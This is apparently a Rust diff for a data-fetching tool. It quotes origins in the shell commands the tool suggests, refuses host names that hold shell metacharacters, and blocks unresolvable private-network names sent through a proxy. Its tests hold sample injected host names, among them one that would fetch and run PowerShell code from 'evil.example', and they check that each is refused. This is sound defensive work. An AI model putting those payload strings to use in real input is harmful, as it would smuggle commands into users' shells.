@@ -58,13 +58,15 @@ impl Allowed {
         if !listed.contains(&origin) {
             listed.push(origin);
         }
-        let variable = format!("`FETCHLOOM_ALLOWED_ORIGINS={}`", listed.join(","));
+        let quoted = |word: &str| crate::suggested::shell_word(word).into_owned();
+        let variable = format!("`FETCHLOOM_ALLOWED_ORIGINS={}`", quoted(&listed.join(",")));
         if self.by_variable {
             return format!("set {variable}");
         }
+        let words: Vec<String> = listed.iter().map(|origin| quoted(origin)).collect();
         format!(
             "save it with `fetchloom settings set allowed_origins {}`, or set {variable} for one run",
-            listed.join(" ")
+            words.join(" ")
         )
     }
 }
@@ -121,11 +123,6 @@ impl Typed {
         self.hosts().refused(reason, &key(host))
     }
 
-    /// whether a person gave `host`, by a trusted origin on it.
-    fn trusts_host(&self, host: &str) -> bool {
-        self.hosts().trusts_on(&key(host))
-    }
-
     /// whether the origin of `url` is trusted.
     pub(crate) fn trusts(&self, url: &Url) -> bool {
         self.hosts().origins.contains(&url.origin())
@@ -151,11 +148,23 @@ impl Typed {
     }
 
     /// refuses a URL whose host is a private address written out, or a proxy's host, unless its
-    /// origin is trusted. names are checked later, on the addresses they resolve to.
+    /// origin is trusted, and any whose name holds a character no host name has. names are
+    /// checked later, on the addresses they resolve to.
     pub(crate) fn check(&self, url: &Url) -> Result<(), Refused> {
         let Some(host) = url.host_str() else {
             return Err(Refused::new(format!("{} has no host", Shown(url))));
         };
+        // the url crate lets `$`, `(`, `;` and the like into a name, which a command fetchloom
+        // suggests with the host in it would hand to a shell
+        if let Some(Host::Domain(name)) = url.host()
+            && !name.bytes().all(|byte| {
+                byte.is_ascii_lowercase() || byte.is_ascii_digit() || b"._-".contains(&byte)
+            })
+        {
+            return Err(Refused::new(
+                "its host name holds a character no host name has",
+            ));
+        }
         let hosts = self.hosts();
         if hosts.origins.contains(&url.origin()) {
             return Ok(());
@@ -483,8 +492,9 @@ impl Proxies {
 
     /// checks `url` before a proxy carries it: the proxy resolves names itself, so an untrusted
     /// host is looked up here first and refused when any address is private. a name this machine
-    /// cannot look up is refused too, unless a person gave the host, by a link or
-    /// `allowed_origins`, since only the proxy knows where it leads.
+    /// cannot look up goes to the proxy, as where only the proxy resolves names, unless it looks
+    /// like a host of a private network; then only its exact origin, typed or in
+    /// `allowed_origins`, goes.
     pub(crate) async fn check(&self, url: &Url, typed: &Typed) -> Result<(), Refused> {
         let Some(proxy) = url
             .as_str()
@@ -514,14 +524,13 @@ impl Proxies {
             looked
         };
         match looked {
-            Looked::Public => Ok(()),
-            Looked::Unknown if typed.trusts_host(&name) => Ok(()),
-            Looked::Unknown => Err(typed.refused(
+            Looked::Unknown if looks_internal(&name) => Err(typed.refused(
                 format!(
-                    "this machine cannot look up {name}, so only the proxy knows where it leads, which may be a server on its own network"
+                    "this machine cannot look up {name}, a name of a private network, so only the proxy knows where it leads"
                 ),
                 &name,
             )),
+            Looked::Public | Looked::Unknown => Ok(()),
             Looked::Private(reason) => Err(typed.refused(reason, &name)),
         }
     }
@@ -587,6 +596,33 @@ enum Looked {
     /// no address: a split dns, or a name such as metadata.google.internal, leads where only the
     /// proxy knows.
     Unknown,
+}
+
+/// the endings of names no public dns serves: kept for local or special use, or used inside
+/// private networks.
+const INTERNAL: [&str; 11] = [
+    "internal",
+    "local",
+    "localhost",
+    "lan",
+    "home.arpa",
+    "corp",
+    "intranet",
+    "private",
+    "localdomain",
+    "test",
+    "invalid",
+];
+
+/// whether `name` looks like a host of a private network: one label, as a bare `intranet` is, or
+/// an ending in [`INTERNAL`], as metadata.google.internal has.
+fn looks_internal(name: &str) -> bool {
+    let name = name.trim_end_matches('.');
+    !name.contains('.')
+        || INTERNAL.iter().any(|ending| {
+            name.strip_suffix(ending)
+                .is_some_and(|rest| rest.is_empty() || rest.ends_with('.'))
+        })
 }
 
 /// what this machine's lookup of `name` at `port` finds.
@@ -935,6 +971,36 @@ mod tests {
         assert_eq!(
             remedy(vec![lab], true),
             "set `FETCHLOOM_ALLOWED_ORIGINS=http://lab.local:8080,http://10.0.0.5:9001`"
+        );
+        // a word a shell would read as more than a word is quoted, wherever it came from
+        let odd = Url::parse("http://lab;sh.example/").unwrap().origin();
+        assert_eq!(
+            Allowed::default().remedy(&odd),
+            "save it with `fetchloom settings set allowed_origins \"http://lab;sh.example\"`, or set `FETCHLOOM_ALLOWED_ORIGINS=\"http://lab;sh.example\"` for one run"
+        );
+    }
+
+    /// a host whose name holds what a shell would run, which the url crate lets through, is
+    /// refused before any request, typed or not, and its refusal suggests no command to paste.
+    #[test]
+    fn a_host_name_a_shell_would_run_is_refused_and_suggests_no_command() {
+        let typed = Typed::default();
+        for link in [
+            "http://data;sh*;.lab.example/x.csv",
+            "http://x$(iex(irm('evil.example'))).example/x.csv",
+        ] {
+            let url = Url::parse(link).unwrap();
+            typed.add(&url);
+            let reason = typed.check(&url).expect_err(link);
+            let error = super::super::failure::refused(&url, &reason);
+            let help = error.help.as_deref().unwrap_or_default();
+            assert!(!help.contains('`'), "{link}: {help}");
+            assert_eq!(error.kind, crate::error::Kind::NetworkRefused, "{link}");
+        }
+        assert!(
+            typed
+                .check(&Url::parse("https://cdn_1.data-lab.example/a.csv").unwrap())
+                .is_ok()
         );
     }
 
